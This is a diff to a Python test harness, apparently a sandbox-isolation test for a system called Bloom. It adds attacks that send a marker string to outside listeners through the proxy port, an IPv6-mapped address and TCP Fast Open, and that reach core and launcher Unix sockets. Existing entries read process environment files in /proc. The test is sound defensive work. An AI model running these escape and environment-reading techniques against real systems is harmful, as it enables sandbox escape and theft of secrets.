@@ -54,6 +54,34 @@ def _connect(host, port):
     return f"connected to {host}:{port}"
 
 
+def _exfiltrate(host, port, family=socket.AF_INET):
+    """Sends a secret to a listener the test runs outside, directly."""
+    with socket.socket(family, socket.SOCK_STREAM) as connection:
+        connection.settimeout(5)
+        connection.connect((host, port))
+        connection.sendall(b"exfiltrated")
+    return f"sent to {host}:{port}"
+
+
+def _fast_open(host, port):
+    """Connects with TCP Fast Open, which connects inside `sendto`.
+
+    The socket blocks, so `sendto` returns once the connection is made.
+    """
+    with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as connection:
+        connection.sendto(b"exfiltrated", socket.MSG_FASTOPEN, (host, port))
+        return f"sent to {connection.getpeername()}"
+
+
+def _core_socket(path):
+    """Asks core for its health over a Unix socket path."""
+    with socket.socket(socket.AF_UNIX) as connection:
+        connection.settimeout(5)
+        connection.connect(path)
+        connection.sendall(b"GET /healthz HTTP/1.1\r\nHost: core\r\n\r\n")
+        return connection.recv(64).decode(errors="replace")
+
+
 def _proxy(target, authenticate=True):
     proxy = urllib.parse.urlsplit(os.environ["HTTPS_PROXY"])
     connection = socket.create_connection(
@@ -125,6 +153,9 @@ def run(phase):
     """Runs every attack of a phase, `install` or `runtime`."""
     targets = json.loads((HERE / "targets.json").read_text())
     postgres, models = targets["postgres"], targets["models"]
+    # Listeners the test runs outside Bloom: one on the egress proxy's port,
+    # which Landlock lets a module with network connect to, one on another.
+    proxy_port, other_port = targets["outside_proxy_port"], targets["outside"]
     attacks = {
         "read_launcher_environ": lambda: _read("/proc/1/environ"),
         "read_core_environ": lambda: _read(f"/proc/{_core_pid()}/environ"),
@@ -150,6 +181,20 @@ def run(phase):
         "connect_model_manager": lambda: _connect(*models),
         "connect_internet": lambda: _connect("1.1.1.1", 443),
         "connect_lan": lambda: _connect(_gateway(), postgres[1]),
+        "connect_outside_on_proxy_port": lambda: _exfiltrate(*proxy_port),
+        "connect_outside_on_proxy_port_ipv6": lambda: _exfiltrate(
+            f"::ffff:{proxy_port[0]}", proxy_port[1], socket.AF_INET6
+        ),
+        "tcp_fast_open_outside": lambda: _fast_open(*other_port),
+        "connect_core_shared_socket": lambda: _core_socket(
+            "/run/bloom/core/core.sock"
+        ),
+        "connect_launcher": lambda: socket.socket(
+            socket.AF_UNIX, socket.SOCK_SEQPACKET
+        ).connect("/run/bloom/launcher/launcher.sock"),
+        "connect_victim_core_link": lambda: _core_socket(
+            "/run/bloom/modules/victim/core.sock"
+        ),
         "udp_send": lambda: socket.socket(
             socket.AF_INET, socket.SOCK_DGRAM
         ).sendto(b"x", ("8.8.8.8", 53)),
